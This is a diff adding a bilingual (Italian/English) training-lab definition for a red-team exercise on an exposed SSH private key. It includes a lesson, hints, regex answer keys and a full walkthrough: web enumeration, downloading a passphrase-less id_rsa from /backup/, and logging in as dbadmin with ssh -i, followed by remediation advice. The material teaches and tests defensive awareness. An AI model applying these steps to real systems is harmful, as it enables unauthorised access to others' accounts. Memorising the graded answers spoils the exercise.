@@ -1,0 +1,271 @@
+id: rt04-sshkey
+path: redteam
+area: redteam
+level: facile
+score: 4
+order: 4
+tags: [lateral-movement, ssh-key, credentials, redteam]
+guides: [metodo, report]
+cwes: [522, 312]
+title: {it: "RT04 · Chiave SSH esposta", en: "RT04 · Exposed SSH key"}
+summary:
+  it: "Un backup lasciato online espone una chiave privata SSH senza passphrase: scaricala e accedi come dbadmin."
+  en: "A backup left online exposes a passphrase-less SSH private key: download it and log in as dbadmin."
+lesson:
+  it: |
+    ## Le chiavi private SONO credenziali
+    Una coppia di chiavi SSH funziona cosi: la chiave **pubblica** sta sul server (in
+    `~/.ssh/authorized_keys`) e puo essere data a chiunque; la chiave **privata**
+    (`id_rsa`) resta sul tuo client ed e il **segreto** che dimostra chi sei. Chi possiede
+    la chiave privata *e* l'identita a cui corrisponde: non serve nessuna password.
+
+    ### 1. Perche un leak di chiave e cosi grave
+    Se la chiave privata **non ha una passphrase**, e un segreto in chiaro: chiunque la
+    legga puo autenticarsi subito, senza indovinare niente (CWE-522, credenziali protette
+    in modo insufficiente; CWE-312, segreto memorizzato in chiaro). Non c'e brute force da
+    fare, non scatta nessun lockout: la chiave *e* l'accesso.
+
+    ### 2. Come finiscono esposte
+    Le chiavi private escono di casa in modi banali e ripetuti:
+    - un **backup** copiato nella docroot di un sito (`/backup/`, `/old/`);
+    - un repository git pubblico con `id_rsa` committato per errore;
+    - permessi troppo larghi (`id_rsa` leggibile da tutti invece di `0600`);
+    - un dump o uno snapshot lasciato su uno share di rete.
+
+    ### 3. Il movimento laterale
+    In un pentest la chiave trovata su un host spesso apre **un altro** account o **un'altra**
+    macchina: e *lateral movement*. Qui la trovi esposta via web e la usi per entrare come
+    l'utente a cui appartiene.
+
+    Il metodo: trovi la chiave, le dai i permessi giusti (`chmod 600`, altrimenti SSH la
+    rifiuta), e ti autentichi con `ssh -i`.
+  en: |
+    ## Private keys ARE credentials
+    An SSH key pair works like this: the **public** key lives on the server (in
+    `~/.ssh/authorized_keys`) and can be handed to anyone; the **private** key (`id_rsa`)
+    stays on your client and is the **secret** that proves who you are. Whoever holds the
+    private key *is* the identity it maps to: no password needed.
+
+    ### 1. Why a key leak is so serious
+    If the private key **has no passphrase**, it is a cleartext secret: anyone who reads it
+    can authenticate immediately, with nothing to guess (CWE-522, insufficiently protected
+    credentials; CWE-312, cleartext storage of a secret). There is no brute force to run and
+    no lockout trips: the key *is* the access.
+
+    ### 2. How they get exposed
+    Private keys leave home in dull, repeated ways:
+    - a **backup** copied into a site's docroot (`/backup/`, `/old/`);
+    - a public git repo with `id_rsa` committed by mistake;
+    - permissions too wide (`id_rsa` world-readable instead of `0600`);
+    - a dump or snapshot left on a network share.
+
+    ### 3. The lateral movement
+    In a pentest a key found on one host often opens **another** account or **another**
+    machine: that is *lateral movement*. Here you find it exposed over the web and use it to
+    log in as the user it belongs to.
+
+    The method: find the key, give it the right permissions (`chmod 600`, otherwise SSH
+    refuses it), and authenticate with `ssh -i`.
+briefing:
+  it: |
+    **Scenario.** *Meridian Data* ti ha autorizzato a testare il suo server
+    **10.66.74.10**. Lo scope e la rete **10.66.74.0/24**. Non hai ricevuto credenziali.
+
+    Sul server gira un **SSH** (porta 22) configurato per il **solo accesso a chiave**
+    (niente password) e un **sito web** (porta 80). Il login SSH interattivo con password
+    e disabilitato: la strada non e indovinare una password.
+
+    **Obiettivo.** Enumera il web, trova quello che un **backup frettoloso** ha lasciato
+    online, e usalo per accedere via SSH. Recupera la **flag** (formato `ACADEMY{...}`) e
+    rispondi alle domande.
+  en: |
+    **Scenario.** *Meridian Data* authorised you to test its server **10.66.74.10**.
+    Scope is the **10.66.74.0/24** network. You were given no credentials.
+
+    The server runs **SSH** (port 22) configured for **key-only access** (no passwords) and
+    a **website** (port 80). Interactive SSH password login is disabled: the way in is not
+    guessing a password.
+
+    **Goal.** Enumerate the web, find what a **careless backup** left online, and use it to
+    log in over SSH. Recover the **flag** (format `ACADEMY{...}`) and answer the questions.
+networks:
+  - {name: lan, subnet: 10.66.74.0/24, attacker: true}
+hosts:
+  - name: box
+    build: box
+    hostname: dbhost
+    ips: {lan: 10.66.74.10}
+    mem_mb: 80
+    cpus: 0.5
+flags:
+  - id: lateral
+    title: {it: "Movimento laterale", en: "Lateral movement"}
+    points: 30
+    host: box
+    path: /home/dbadmin/flag.txt
+    owner: dbadmin:dbadmin
+    mode: "0640"
+questions:
+  - id: esposto
+    points: 10
+    prompt: {it: "Cosa era esposto nel backup online?", en: "What was exposed in the online backup?"}
+    answers: ["re:private.?key|id_rsa|ssh.?key|chiave.?privata"]
+    placeholder: "..."
+  - id: rimedio
+    points: 10
+    prompt: {it: "Qual e un rimedio corretto per l'esposizione di una chiave SSH?", en: "What is a correct fix for an exposed SSH key?"}
+    answers: ["re:passphrase|permission|permessi|0600|never.?backup|mai.?backup|rotate|ruota|secret.?manager|gestore.?di.?segreti"]
+    placeholder: "..."
+  - id: utente
+    points: 10
+    prompt: {it: "Con quale utente sei entrato?", en: "Which user did you become?"}
+    answers: ["re:dbadmin"]
+hints:
+  - cost: 5
+    text: {it: "Enumera il web. Guarda `curl http://10.66.74.10/robots.txt`: c'e un `Disallow: /backup/`. Apri quella cartella nel browser (o `curl http://10.66.74.10/backup/`): il listing mostra i file.", en: "Enumerate the web. Check `curl http://10.66.74.10/robots.txt`: there is a `Disallow: /backup/`. Open that folder in the browser (or `curl http://10.66.74.10/backup/`): the listing shows the files."}
+  - cost: 5
+    text: {it: "Nel backup c'e una chiave privata SSH (`id_rsa`) senza passphrase. Scaricala: `curl -O http://10.66.74.10/backup/id_rsa`. Una chiave privata e una credenziale: con quella entri senza password.", en: "The backup holds a passphrase-less SSH private key (`id_rsa`). Download it: `curl -O http://10.66.74.10/backup/id_rsa`. A private key is a credential: with it you get in without a password."}
+  - cost: 15
+    text: {it: "Soluzione: SSH rifiuta una chiave con permessi larghi, quindi `chmod 600 id_rsa`. Poi `ssh -i id_rsa dbadmin@10.66.74.10` e `cat ~/flag.txt`.", en: "Solution: SSH refuses a key with loose permissions, so `chmod 600 id_rsa`. Then `ssh -i id_rsa dbadmin@10.66.74.10` and `cat ~/flag.txt`."}
+
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.74.10
+    ```
+    Un host con due porte aperte: **22 (SSH)** e **80 (HTTP)**. Un tentativo di login SSH
+    con password viene rifiutato: il server accetta **solo chiavi**
+    (`PasswordAuthentication no`). Indovinare una password non e la strada.
+
+    ## 2. Enumerazione del web
+    Guarda i file "di contorno". Prima `robots.txt`:
+    ```
+    curl http://10.66.74.10/robots.txt
+    ```
+    ```
+    User-agent: *
+    Disallow: /backup/
+    Disallow: /admin/
+    ```
+    La cartella `/backup/` non dovrebbe stare online (un commento HTML nella home lo
+    conferma: *"backup temporaneo ... DA RIMUOVERE ... contiene materiale dell'account
+    dbadmin"*). Aprila: il server espone il **listing**:
+    ```
+    curl http://10.66.74.10/backup/
+    ```
+    ```
+    id_rsa
+    id_rsa.pub
+    ```
+
+    ## 3. Scaricare la chiave privata
+    ```
+    curl -O http://10.66.74.10/backup/id_rsa
+    head -1 id_rsa
+    ```
+    ```
+    -----BEGIN RSA PRIVATE KEY-----
+    ```
+    E una **chiave privata SSH senza passphrase**: una credenziale in chiaro (CWE-522 /
+    CWE-312). Non serve indovinare niente, la chiave *e* l'accesso. Il nome dell'utente a
+    cui appartiene e nel commento (`dbadmin@dbhost backup key`) e nella pagina del sito
+    (`dbadmin@meridian.local`): l'utente e **`dbadmin`**.
+
+    ## 4. Accesso via SSH con la chiave
+    SSH **rifiuta** una chiave privata con permessi troppo larghi
+    (`UNPROTECTED PRIVATE KEY FILE!`): va messa a `0600`.
+    ```
+    chmod 600 id_rsa
+    ssh -i id_rsa dbadmin@10.66.74.10
+    cat ~/flag.txt
+    ```
+    Sei entrato come `dbadmin` **senza password**, usando solo la chiave esposta: e il
+    movimento laterale.
+
+    Variante non interattiva (utile negli script):
+    ```
+    ssh -i id_rsa -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
+        dbadmin@10.66.74.10 'cat /home/dbadmin/flag.txt'
+    ```
+
+    ## Rimedi
+    - **Proteggi le chiavi private**: permessi `0600` (mai leggibili da altri), e metti
+      sempre una **passphrase** sulla chiave, cosi un leak non basta da solo.
+    - **Non mettere mai backup/chiavi nella docroot** di un sito ne in repository: tienili
+      fuori dall'accesso pubblico, cifrati.
+    - **Ruota subito** la chiave esposta: rimuovi la pubblica compromessa da
+      `authorized_keys`, genera una nuova coppia, e verifica gli accessi recenti.
+    - **Usa un gestore di segreti** (vault) o un **bastion host** per l'accesso SSH, invece
+      di spargere chiavi in giro; valuta certificati SSH a breve scadenza.
+    - `robots.txt` non protegge nulla: indica solo la strada. Non usarlo per "nascondere".
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.74.10
+    ```
+    One host with two open ports: **22 (SSH)** and **80 (HTTP)**. A password SSH login is
+    rejected: the server accepts **keys only** (`PasswordAuthentication no`). Guessing a
+    password is not the way.
+
+    ## 2. Web enumeration
+    Look at the "side" files. First `robots.txt`:
+    ```
+    curl http://10.66.74.10/robots.txt
+    ```
+    ```
+    User-agent: *
+    Disallow: /backup/
+    Disallow: /admin/
+    ```
+    The `/backup/` folder should not be online (an HTML comment on the home page confirms
+    it: *"temporary backup ... TO BE REMOVED ... contains dbadmin account material"*). Open
+    it: the server exposes the **listing**:
+    ```
+    curl http://10.66.74.10/backup/
+    ```
+    ```
+    id_rsa
+    id_rsa.pub
+    ```
+
+    ## 3. Download the private key
+    ```
+    curl -O http://10.66.74.10/backup/id_rsa
+    head -1 id_rsa
+    ```
+    ```
+    -----BEGIN RSA PRIVATE KEY-----
+    ```
+    It is a **passphrase-less SSH private key**: a cleartext credential (CWE-522 / CWE-312).
+    Nothing to guess, the key *is* the access. The owner's username is in the comment
+    (`dbadmin@dbhost backup key`) and on the site page (`dbadmin@meridian.local`): the user
+    is **`dbadmin`**.
+
+    ## 4. Log in over SSH with the key
+    SSH **refuses** a private key with permissions that are too open
+    (`UNPROTECTED PRIVATE KEY FILE!`): set it to `0600`.
+    ```
+    chmod 600 id_rsa
+    ssh -i id_rsa dbadmin@10.66.74.10
+    cat ~/flag.txt
+    ```
+    You logged in as `dbadmin` **with no password**, using only the exposed key: that is the
+    lateral movement.
+
+    Non-interactive variant (handy in scripts):
+    ```
+    ssh -i id_rsa -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
+        dbadmin@10.66.74.10 'cat /home/dbadmin/flag.txt'
+    ```
+
+    ## Remediation
+    - **Protect private keys**: `0600` permissions (never readable by others), and always put
+      a **passphrase** on the key, so a leak alone is not enough.
+    - **Never place backups/keys in a site's docroot** or in a repository: keep them out of
+      public reach, encrypted.
+    - **Rotate the exposed key now**: remove the compromised public key from
+      `authorized_keys`, generate a new pair, and review recent logins.
+    - **Use a secrets manager** (vault) or a **bastion host** for SSH access instead of
+      scattering keys around; consider short-lived SSH certificates.
+    - `robots.txt` protects nothing: it only points the way. Do not use it to "hide" things.
